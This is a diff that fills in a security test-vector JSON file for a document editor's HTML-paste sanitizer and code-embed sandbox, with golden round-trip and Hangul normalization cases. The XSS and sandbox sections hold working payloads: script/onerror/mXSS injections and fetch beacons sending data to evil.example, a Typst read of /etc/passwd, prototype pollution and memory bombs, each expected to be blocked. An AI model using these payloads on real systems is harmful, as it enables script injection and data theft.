@@ -1,29 +1,657 @@
 {
-  "version": "0.1-skeleton",
-  "source": "R&D-C3 v2 (52번), 45번 C2 v2",
-  "xss_csp": [
-    { "id": "X01", "class": "script-tag", "input_html": "TBD", "expect": { "script_exec": 0, "network_req": 0 } },
-    { "id": "X02", "class": "img-onerror", "input_html": "TBD", "expect": { "script_exec": 0, "network_req": 0 } },
-    { "id": "X03", "class": "svg-onload", "input_html": "TBD", "expect": { "script_exec": 0, "network_req": 0 } },
-    { "id": "X04", "class": "javascript-href", "input_html": "TBD", "expect": { "script_exec": 0, "network_req": 0 } },
-    { "id": "X05", "class": "iframe-srcdoc", "input_html": "TBD", "expect": { "script_exec": 0, "network_req": 0 } },
-    { "id": "X06", "class": "style-url-exfil", "input_html": "TBD", "expect": { "script_exec": 0, "network_req": 0 } },
-    { "id": "X07", "class": "meta-refresh", "input_html": "TBD", "expect": { "script_exec": 0, "network_req": 0 } },
-    { "id": "X08", "class": "form-action", "input_html": "TBD", "expect": { "script_exec": 0, "network_req": 0 } },
-    { "id": "X09", "class": "mxss-namespace", "input_html": "TBD", "expect": { "script_exec": 0, "network_req": 0 } },
-    { "id": "X10", "class": "typst-raw-injection", "input_text": "TBD", "expect": { "compile_error_safe": true, "file_read": 0 } }
+  "schema": "repaginate-embed-vectors/v1",
+  "version": "1.0",
+  "revision": "1.0.1 (2026-12-18) — 84-클로드B C1 반영: limits.block_bytes 65,536 B 통과·65,537 B 차단 경계 벡터 2건(code_embed_gate_b_boundary B01·B02) 추가. E1~E5·X·V·N·G 구성은 불변.",
+  "updated": "2026-12-18",
+  "replaces": "tests/security/embed-vectors.json version 0.1-skeleton (68-클로드 §4-3, 자리표시자 상태)",
+  "sources": [
+    "R&D-C3 v2 — 52-클로드B §3 (V04 JSON.parse · V07 eTLD+1 사전 확인), 54-피클 3단계 총괄 PASS",
+    "R&D-C2 v2 — 52-클로드B §2 (G01 정규화 보강), 54-피클 PASS",
+    "17번 #204 (2026-12-16 07:24 KST) — v4.2-patch1 §2.5 postMessage 규격 · Gate B E1~E5",
+    "CB4-a ②안 — 71-피클 확정, 73-클로드B normalizePaste.ts, 54-피클 §2 (U+2500→U+2014)",
+    "v4.2-patch1 §2.4~§2.5 (2026-12-16) — 왕복 허용 5종·금지 5종, Code Embed 보안"
   ],
+  "naming_note": "E1~E5는 17번 #204의 Gate B Code Embed 악성 페이로드 5종이며, 46번 §5-4의 문서·운영 감사 ID(E1~E6: 기준선 인용·출처 원문 등)와는 별개 체계다. X01~X10은 HTML 붙여넣기 살균 경로, V01~V10은 52-클로드B C3 v2 Code Embed 샌드박스 공격 케이스다. B01·B02는 84-클로드B C1이 지적한 `limits.block_bytes`(65,536 B) 경계 통과·차단 쌍으로, E1~E5(E4는 높이 폭탄)와 별개 체계다.",
+  "xss_csp": [
+    {
+      "id": "X01",
+      "class": "script-tag",
+      "surface": "html-paste",
+      "input_html": "<p>본문</p><script>window.__rp_xss=(window.__rp_xss||0)+1;fetch('https://evil.example/x01')</script>",
+      "expect": {
+        "script_exec": 0,
+        "network_req": 0
+      },
+      "pass_check": "파싱 후 window.__rp_xss === undefined, evil.example 요청 0건, 본문 텍스트 보존"
+    },
+    {
+      "id": "X02",
+      "class": "img-onerror",
+      "surface": "html-paste",
+      "input_html": "<img src=\"x\" onerror=\"window.__rp_xss=1;fetch('https://evil.example/x02')\">",
+      "expect": {
+        "script_exec": 0,
+        "network_req": 0
+      },
+      "pass_check": "onerror 속성 제거(또는 속성 허용목록 외 폐기), window.__rp_xss === undefined, evil.example 요청 0건"
+    },
+    {
+      "id": "X03",
+      "class": "svg-onload",
+      "surface": "html-paste",
+      "input_html": "<svg xmlns=\"http://www.w3.org/2000/svg\" onload=\"window.__rp_xss=1;fetch('https://evil.example/x03')\"><circle r=\"4\"/></svg>",
+      "expect": {
+        "script_exec": 0,
+        "network_req": 0
+      },
+      "pass_check": "svg onload 제거, window.__rp_xss === undefined, evil.example 요청 0건"
+    },
+    {
+      "id": "X04",
+      "class": "javascript-href",
+      "surface": "html-paste",
+      "input_html": "<a href=\"javascript:window.__rp_xss=1;fetch('https://evil.example/x04')\">링크</a>",
+      "expect": {
+        "script_exec": 0,
+        "network_req": 0
+      },
+      "pass_check": "href가 javascript: 스킴으로 남지 않음(제거 또는 무력화), 링크 클릭 시 script_exec 0·요청 0건"
+    },
+    {
+      "id": "X05",
+      "class": "iframe-srcdoc",
+      "surface": "html-paste",
+      "input_html": "<iframe srcdoc=\"<script>parent.__rp_xss=1;fetch('https://evil.example/x05')</script>\"></iframe>",
+      "expect": {
+        "script_exec": 0,
+        "network_req": 0
+      },
+      "pass_check": "iframe·srcdoc은 허용목록 밖이라 제거, window.__rp_xss === undefined, evil.example 요청 0건"
+    },
+    {
+      "id": "X06",
+      "class": "style-url-exfil",
+      "surface": "html-paste",
+      "input_html": "<div style=\"background-image:url('https://evil.example/x06.png');width:10px;height:10px\">x</div>",
+      "expect": {
+        "script_exec": 0,
+        "network_req": 0
+      },
+      "pass_check": "style의 외부 URL 제거(인라인 스타일은 허용목록만), evil.example 요청 0건"
+    },
+    {
+      "id": "X07",
+      "class": "meta-refresh",
+      "surface": "html-paste",
+      "input_html": "<meta http-equiv=\"refresh\" content=\"0;url=https://evil.example/x07\">",
+      "expect": {
+        "script_exec": 0,
+        "network_req": 0
+      },
+      "pass_check": "meta 태그 제거, 페이지 이동 0회, evil.example 요청 0건"
+    },
+    {
+      "id": "X08",
+      "class": "form-action",
+      "surface": "html-paste",
+      "input_html": "<form action=\"https://evil.example/x08\" method=\"post\"><input name=\"q\" value=\"x\"><button>전송</button></form>",
+      "expect": {
+        "script_exec": 0,
+        "network_req": 0
+      },
+      "pass_check": "form·action 제거, 제출 시도 시 요청 0건(부모 CSP form-action 'none'과 이중 방어)"
+    },
+    {
+      "id": "X09",
+      "class": "mxss-namespace",
+      "surface": "html-paste",
+      "input_html": "<math><mtext><table><mglyph><style><img src=x onerror=\"window.__rp_xss=1;fetch('https://evil.example/x09')\"></style></mglyph></table></mtext></math>",
+      "expect": {
+        "script_exec": 0,
+        "network_req": 0
+      },
+      "pass_check": "DOMPurify 재파싱(직렬화→재파싱) 뒤에도 onerror·script 0건, window.__rp_xss === undefined"
+    },
+    {
+      "id": "X10",
+      "class": "typst-raw-injection",
+      "surface": "tex/typst-path",
+      "input_text": "정리]\n#import \"/etc/passwd\": x\n#read(\"/etc/passwd\")\n#eval(\"1+1\")\n[닫기",
+      "expect": {
+        "compile_error_safe": true,
+        "file_read": 0
+      },
+      "pass_check": "escapeTypstText 통과 후 Typst 소스에 원시 #import·#eval·#read 0건, /etc/passwd 파일 읽기 0회, 컴파일은 코드 블록으로만 성공"
+    }
+  ],
+  "code_embed_protocol": {
+    "source": "17번 #204 (2026-12-16 07:24 KST) — v4.2-patch1 §2.5",
+    "sandbox_origin": "https://repaginate-sandbox.pages.dev",
+    "parent_handler_checks": [
+      "event.origin === SANDBOX_ORIGIN",
+      "event.source === iframe.contentWindow",
+      "event.data.type ∈ {init_ok, ping, pong, resize} (그 외 즉시 return)"
+    ],
+    "allowed_messages": [
+      {
+        "dir": "sandbox→parent",
+        "type": "init_ok",
+        "shape": {
+          "type": "init_ok",
+          "nonce": "string"
+        },
+        "timeout_ms": 500,
+        "on_timeout": "iframe.remove()"
+      },
+      {
+        "dir": "both",
+        "type": "ping/pong",
+        "shape": {
+          "type": "ping|pong",
+          "seq": "number"
+        },
+        "interval_ms": 500,
+        "watchdog_ms": {
+          "editor": 1500,
+          "viewer": 3000
+        },
+        "on_timeout": "iframe.remove() + 에러 배지 표시"
+      },
+      {
+        "dir": "sandbox→parent",
+        "type": "resize",
+        "shape": {
+          "type": "resize",
+          "height": "number (Number.isFinite)"
+        },
+        "clamp": {
+          "min": 40,
+          "max": 2000
+        },
+        "on_timeout": null
+      }
+    ],
+    "limits": {
+      "concurrent_runs": 1,
+      "blocks_per_document": 20,
+      "block_bytes": 65536
+    }
+  },
+  "code_embed_gate_b": [
+    {
+      "id": "E1",
+      "name": "무한 루프 UI 동결",
+      "payload": "while(true){}",
+      "expect": {
+        "iframeRemovedWithinMs": 1500,
+        "parentFps": 60,
+        "parentResponsive": true
+      },
+      "pass_check": "부모 워치독 1.5s 내 iframe.remove() 회수, 부모 에디터 타이핑·스크롤 60fps 유지"
+    },
+    {
+      "id": "E2",
+      "name": "부모 DOM·쿠키·저장소 탈취",
+      "payload": "window.parent.document; top.localStorage",
+      "expect": {
+        "parentAccess": 0,
+        "securityErrors": 2
+      },
+      "pass_check": "sandbox=\"allow-scripts\" 단독 + 별도 eTLD+1로 SecurityError 차단 (접근 0건)"
+    },
+    {
+      "id": "E3",
+      "name": "외부 네트워크 유출(Exfiltration)",
+      "payload": "fetch('https://example.com'); new Image().src='https://example.com/e3.png'",
+      "expect": {
+        "externalRequests": 0
+      },
+      "pass_check": "샌드박스 CSP connect-src 'none'; img-src data: blob:로 요청 0건 차단"
+    },
+    {
+      "id": "E4",
+      "name": "높이 폭탄(Layout DoS)",
+      "payload": "parent.postMessage({type:'resize', height: 9999999}, '*')",
+      "expect": {
+        "heightMax": 2000,
+        "layoutCollapse": 0
+      },
+      "pass_check": "부모 클램프 2000px 상한 적용 (레이아웃 붕괴 0건)"
+    },
+    {
+      "id": "E5",
+      "name": "PDF Typst 인젝션·양방향 제어문자",
+      "payload": "#eval(\"1+1\") ‮RLO‬",
+      "expect": {
+        "typstExec": 0,
+        "bidiChars": 0,
+        "output": "code-block"
+      },
+      "pass_check": "escapeTypstText + 제어/양방향 문자(U+202A~202E, U+2066~2069) 제거 후 순수 코드 블록 출력 (실행 0건)"
+    }
+  ],
+  "code_embed_gate_b_boundary": [
+    {
+      "id": "B01",
+      "name": "1블록 65,536 B — 허용 상한(경계 포함)",
+      "derived_from": "84-클로드B §3 C1 (2026-12-17 교차감사) · 83-피클 A3(limits.block_bytes = 65536 설정값)",
+      "limit_field": "code_embed_protocol.limits.block_bytes",
+      "limit_bytes": 65536,
+      "payload_bytes": 65536,
+      "payload_rule": "\"a\"(U+0061) 65536자 반복 — UTF-8에서 1자 = 1바이트이므로 TextEncoder().encode(x).length === 65536",
+      "expect": {
+        "accepted": true,
+        "rejected": 0,
+        "iframesMounted": 1,
+        "codeBytesPreserved": true
+      },
+      "pass_check": "block_bytes 이하이므로 거부 0건·iframe 1개 마운트, PDF 경로 code block 바이트 65536 보존(금지④ 무손실)"
+    },
+    {
+      "id": "B02",
+      "name": "1블록 65,537 B — 차단(1바이트 초과)",
+      "derived_from": "84-클로드B §3 C1 (2026-12-17 교차감사) · 83-피클 A3(limits.block_bytes = 65536 설정값)",
+      "limit_field": "code_embed_protocol.limits.block_bytes",
+      "limit_bytes": 65536,
+      "payload_bytes": 65537,
+      "payload_rule": "\"a\"(U+0061) 65537자 반복 — 상한 65536 + 1바이트",
+      "expect": {
+        "accepted": false,
+        "rejected": 1,
+        "error": "block-too-large",
+        "iframesMounted": 0
+      },
+      "pass_check": "65,537 B는 iframe 생성 전에 즉시 거부(error=block-too-large, iframe 0개), 문서는 나머지 블록으로 계속 렌더(부분 실패 격리)"
+    }
+  ],
+  "c3_v2_attack_cases": [
+    {
+      "id": "V01",
+      "audit": [
+        "C5"
+      ],
+      "name": "infinite loop UI freeze",
+      "code": "while(true){}",
+      "expect": {
+        "iframeRemovedWithinMs": 1500,
+        "viewerIframeRemovedWithinMs": 3000,
+        "parentResponsive": true
+      }
+    },
+    {
+      "id": "V02",
+      "audit": [
+        "C2",
+        "C10"
+      ],
+      "name": "parent DOM / top-navigation",
+      "code": "try{parent.document.body.innerHTML=''}catch(e){};try{top.location='https://evil.example'}catch(e){}",
+      "expect": {
+        "securityErrors": 2,
+        "parentDomUnchanged": true,
+        "parentUrlUnchanged": true
+      }
+    },
+    {
+      "id": "V03",
+      "audit": [
+        "C7"
+      ],
+      "name": "origin spoof resize",
+      "external": true,
+      "message": {
+        "type": "resize",
+        "height": 99999
+      },
+      "expect": {
+        "iframeHeightDelta": 0
+      }
+    },
+    {
+      "id": "V04",
+      "audit": [
+        "C7"
+      ],
+      "name": "postMessage prototype pollution",
+      "send": [
+        "JSON.parse('{\"type\":\"resize\",\"height\":5,\"__proto__\":{\"polluted\":1}}')",
+        "JSON.parse('{\"type\":\"resize\",\"height\":5,\"constructor\":{\"prototype\":{\"polluted\":1}}}')"
+      ],
+      "expect": [
+        "({}).polluted === undefined",
+        "Object.prototype.hasOwnProperty('polluted') === false",
+        "부모 상태 객체의 Object.getPrototypeOf(state) === Object.prototype",
+        "허용 키(type,height) 외 키는 버리고 새 객체로 재구성"
+      ],
+      "verdict": "expect 4개 모두 true → PASS, 하나라도 false → FAIL",
+      "precondition": "수신 쪽에서 Object.keys(e.data)에 __proto__가 실제로 보이는지 먼저 확인(안 보이면 케이스 무효 → 판정 보류)"
+    },
+    {
+      "id": "V05",
+      "audit": [
+        "C2"
+      ],
+      "name": "popup / dialog / form / download",
+      "code": "window.open('about:blank');try{alert(1)}catch(e){};document.body.innerHTML='<form action=https://evil.example><button>x</button></form>';document.querySelector('form').submit()",
+      "expect": {
+        "newWindows": 0,
+        "dialogs": 0,
+        "requests": 0,
+        "downloads": 0
+      }
+    },
+    {
+      "id": "V06",
+      "audit": [
+        "C1",
+        "C10"
+      ],
+      "name": "fetch / beacon / localStorage",
+      "code": "fetch('https://evil.example').catch(()=>{});new Image().src='https://evil.example/b';try{localStorage.x}catch(e){}",
+      "expect": {
+        "externalRequests": 0
+      }
+    },
+    {
+      "id": "V07",
+      "audit": [
+        "C5",
+        "C1"
+      ],
+      "name": "memory bomb",
+      "code": "let a=[];for(;;)a.push(new Array(1e6))",
+      "expect": {
+        "parentAlive": true,
+        "iframeRemoved": true
+      },
+      "precondition": "Gate B 전: 스테이징 샌드박스 오리진과 앱 오리진의 eTLD+1(공개 접미사 목록 기준)이 다른지 먼저 확인. 같으면 V07은 PASS가 아니라 [BLOCKED]."
+    },
+    {
+      "id": "V08",
+      "audit": [
+        "C6"
+      ],
+      "name": "resource limits",
+      "inject": {
+        "blockBytes": 66560,
+        "blockCount": 21,
+        "concurrentRuns": 2
+      },
+      "expect": {
+        "rejected": 3,
+        "maxLiveIframes": 1
+      }
+    },
+    {
+      "id": "V09",
+      "audit": [
+        "C8"
+      ],
+      "name": "typst escape + bidi",
+      "code": "] #import \"x\" [ ‮abc⁦",
+      "path": "pdf",
+      "expect": {
+        "rawTypstImport": 0,
+        "bidiChars": 0
+      }
+    },
+    {
+      "id": "V10",
+      "audit": [
+        "C8"
+      ],
+      "name": "forged snapshot",
+      "snapshots": [
+        "data:image/png;base64,AAAA",
+        "<2.5MB png>",
+        "<svg as png>"
+      ],
+      "expect": {
+        "fallbackToCodeBlock": 3,
+        "imageDecodeCalls": 0
+      }
+    }
+  ],
+  "normalization": {
+    "source": "71-피클 확정 CB4-a ②안 · 73-클로드B normalizePaste.ts §2 · 54-피클 §2 L2(U+2500→U+2014)",
+    "rule": "한글 음절·자모 구간(U+1100~11FF, U+A960~A97F, U+D7B0~D7FF, U+AC00~D7A3)만 NFC로 합친다. 그 밖의 문자(호환 한자 U+F900~FAFF 등)는 코드포인트 원형을 보존한다. U+2500(─)은 U+2014(—)로 치환한다.",
+    "implementation": "src/normalizePaste.ts",
+    "vectors": [
+      {
+        "id": "N01",
+        "rule": "hangul-run-nfc",
+        "input": "한글 문서",
+        "expected": "한글 문서"
+      },
+      {
+        "id": "N02",
+        "rule": "u2500→u2014",
+        "input": "가─나",
+        "expected": "가—나"
+      },
+      {
+        "id": "N03",
+        "rule": "middle-dot-preserved",
+        "input": "가·나",
+        "expected": "가·나"
+      },
+      {
+        "id": "N04",
+        "rule": "nbsp-preserved",
+        "input": "A B",
+        "expected": "A B"
+      },
+      {
+        "id": "N05",
+        "rule": "official-symbols-9",
+        "input": "x■y□z▲a▶b○c●d（e）f～g",
+        "expected": "x■y□z▲a▶b○c●d（e）f～g"
+      },
+      {
+        "id": "N06",
+        "rule": "compat-hanja-preserved",
+        "input": "音樂",
+        "expected": "音樂"
+      },
+      {
+        "id": "N07",
+        "rule": "compat-hanja-adjacent-nfd-hangul",
+        "input": "樂법령",
+        "expected": "樂법령"
+      },
+      {
+        "id": "N08",
+        "rule": "lv-plus-t-compose",
+        "input": "각",
+        "expected": "각"
+      },
+      {
+        "id": "N09",
+        "rule": "compat-hanja-range-preserved",
+        "input": "豈樂兀﫿",
+        "expected": "豈樂兀﫿"
+      },
+      {
+        "id": "N10",
+        "rule": "other-nfc-targets-preserved",
+        "input": "ΩÅ",
+        "expected": "ΩÅ"
+      },
+      {
+        "id": "N11",
+        "rule": "idempotent",
+        "input": "정리 ─ 2단·개조식",
+        "expected": "정리 — 2단·개조식",
+        "idempotent": true
+      },
+      {
+        "id": "N12",
+        "rule": "mixed-hangul-hanja-dash",
+        "input": "한글樂─문서",
+        "expected": "한글樂—문서"
+      },
+      {
+        "id": "N13",
+        "rule": "compat-jamo-u3131-preserved",
+        "input": "ㄱㅏ",
+        "expected": "ㄱㅏ"
+      }
+    ]
+  },
   "golden": [
-    { "id": "G01", "preset": "2col", "source": "TBD" },
-    { "id": "G02", "preset": "2col", "source": "TBD" },
-    { "id": "G03", "preset": "outline", "source": "TBD" },
-    { "id": "G04", "preset": "outline", "source": "TBD" },
-    { "id": "G05", "preset": "report", "source": "TBD" },
-    { "id": "G06", "preset": "report", "source": "TBD" },
-    { "id": "G07", "preset": "2col", "source": "TBD" },
-    { "id": "G08", "preset": "outline", "source": "TBD" },
-    { "id": "G09", "preset": "report", "source": "TBD" },
-    { "id": "G10", "preset": "2col", "source": "TBD" },
-    { "id": "G11", "preset": "roundtrip-hwpx", "source": "TBD", "expect": { "roundtrip_diff": 0 } }
+    {
+      "id": "G01",
+      "title": "제목·문단",
+      "preset": "report",
+      "source": "tests/golden/G01.typ",
+      "input_spec": "Notion HTML 붙여넣기: H1 1·H2 3·H3 6, 문단 20개, 한글 3,000자",
+      "pass_condition": "왕복 후 heading 수·level 배열 일치, 허용①(공백 정규화) 적용 후 본문 문자 수 diff 0 (입력은 NFC 정규화 후 비교 · 52-클로드B C2 v2)",
+      "expect": {
+        "roundtrip_diff_outside_allowed": 0,
+        "typst_pages": 3,
+        "typst_checks_pass": true
+      },
+      "manifest": "tests/golden/manifest.json"
+    },
+    {
+      "id": "G02",
+      "title": "개조식 리스트",
+      "preset": "outline",
+      "source": "tests/golden/G02.typ",
+      "input_spec": "MD: 3단 중첩 리스트 30항목, 체크박스 8개(체크 3·미체크 5)",
+      "pass_condition": "깊이 배열 일치 AND checked=true 정확히 3개",
+      "expect": {
+        "roundtrip_diff_outside_allowed": 0,
+        "typst_pages": 1,
+        "typst_checks_pass": true
+      },
+      "manifest": "tests/golden/manifest.json"
+    },
+    {
+      "id": "G03",
+      "title": "병합 표",
+      "preset": "report",
+      "source": "tests/golden/G03.typ",
+      "input_spec": "HTML 표 6×5, colspan 2건·rowspan 2건, 열 폭 지정",
+      "pass_condition": "병합 속성 4건 모두 존재 AND 열 폭 5값 일치",
+      "expect": {
+        "roundtrip_diff_outside_allowed": 0,
+        "typst_pages": 1,
+        "typst_checks_pass": true
+      },
+      "manifest": "tests/golden/manifest.json"
+    },
+    {
+      "id": "G04",
+      "title": "열 폭 미지정 표",
+      "preset": "report",
+      "source": "tests/golden/G04.typ",
+      "input_spec": "MD 표 4×3, 폭 없음",
+      "pass_condition": "diff가 허용④(균등 배분)만이면 Pass",
+      "expect": {
+        "roundtrip_diff_outside_allowed": 0,
+        "typst_pages": 1,
+        "typst_checks_pass": true
+      },
+      "manifest": "tests/golden/manifest.json"
+    },
+    {
+      "id": "G05",
+      "title": "다중 페이지 표",
+      "preset": "report",
+      "source": "tests/golden/G05.typ",
+      "input_spec": "3열 × 60행, 헤더 행 1",
+      "pass_condition": "AST 행 수 61 일치 AND PDF 2쪽 이상 모든 쪽 첫 행 = 헤더(제목 줄 반복)",
+      "expect": {
+        "roundtrip_diff_outside_allowed": 0,
+        "typst_pages": 2,
+        "typst_checks_pass": true
+      },
+      "manifest": "tests/golden/manifest.json"
+    },
+    {
+      "id": "G06",
+      "title": "컨테이너 2단계",
+      "preset": "report",
+      "source": "tests/golden/G06.typ",
+      "input_spec": "바깥 컨테이너 1(2단) 안에 안쪽 컨테이너 1, 3단계 시도 1건",
+      "pass_condition": "depth=2 보존 AND 3단계 시도는 차단·리포트 1건",
+      "expect": {
+        "roundtrip_diff_outside_allowed": 0,
+        "typst_pages": 1,
+        "typst_checks_pass": true
+      },
+      "manifest": "tests/golden/manifest.json"
+    },
+    {
+      "id": "G07",
+      "title": "codeEmbed",
+      "preset": "2col",
+      "source": "tests/golden/G07.typ",
+      "input_spec": "codeEmbed 2개: (a) 60KB JS (b) U+202E·U+2066 포함 코드, allowViewerExec=false",
+      "pass_condition": "code 바이트 SHA-256 왕복 동일(금지④) AND PDF 경로 출력에서 U+202A~202E·U+2066~2069 0건(C8)",
+      "expect": {
+        "roundtrip_diff_outside_allowed": 0,
+        "typst_pages": 10,
+        "typst_checks_pass": true
+      },
+      "manifest": "tests/golden/manifest.json"
+    },
+    {
+      "id": "G08",
+      "title": "이미지 자산",
+      "preset": "report",
+      "source": "tests/golden/G08.typ",
+      "input_spec": "PNG 2장, 그중 1장을 본문 2곳에서 참조",
+      "pass_condition": "payload ZIP = manifest.json + ast.json + assets 2개(B2) AND 참조 3개 해시 일치",
+      "expect": {
+        "roundtrip_diff_outside_allowed": 0,
+        "typst_pages": 1,
+        "typst_checks_pass": true
+      },
+      "manifest": "tests/golden/manifest.json"
+    },
+    {
+      "id": "G09",
+      "title": "unknown 노드",
+      "preset": "report",
+      "source": "tests/golden/G09.typ",
+      "input_spec": "AST에 에디터가 모르는 블록 1개(type x-future) 주입",
+      "pass_condition": "편집기 왕복 후 unknown 1개 존재 AND 원형 JSON deep-equal",
+      "expect": {
+        "roundtrip_diff_outside_allowed": 0,
+        "typst_pages": 1,
+        "typst_checks_pass": true
+      },
+      "manifest": "tests/golden/manifest.json"
+    },
+    {
+      "id": "G10",
+      "title": "정규화 허용",
+      "preset": "report",
+      "source": "tests/golden/G10.typ",
+      "input_spec": "CRLF 줄바꿈, 연속 공백, 빈 문단 5개, 키 순서 뒤섞인 JSON",
+      "pass_condition": "diff가 허용①(CRLF→LF·공백)·②(빈 문단 트림)·③(키 정렬)만이면 Pass",
+      "expect": {
+        "roundtrip_diff_outside_allowed": 0,
+        "typst_pages": 1,
+        "typst_checks_pass": true
+      },
+      "manifest": "tests/golden/manifest.json"
+    },
+    {
+      "id": "G11",
+      "title": "실문서 10p 혼합",
+      "preset": "2col",
+      "source": "tests/golden/G11.typ",
+      "input_spec": "한글 2단 + 표 2(병합 1) + 리스트 + 이미지 1 + codeEmbed 1 — 루브릭 v2.1: 45번 '약 15,000자 / 10쪽'을 10쪽 우선으로 확정(실측 한글 27,276음절, 15,000자만으로는 약 5.5쪽)",
+      "pass_condition": "(1) 왕복 deep-equal(허용 5종 외 diff 0) (2) .rpage→.pdf 개명 후 뷰어 3종 열림(B4) (3) 로컬 직독 A = R2 공유 B 렌더 4기준 일치(B7·43-피클 §14-2(c))",
+      "expect": {
+        "roundtrip_diff_outside_allowed": 0,
+        "typst_pages": 10,
+        "typst_checks_pass": true
+      },
+      "manifest": "tests/golden/manifest.json"
+    }
   ]
 }
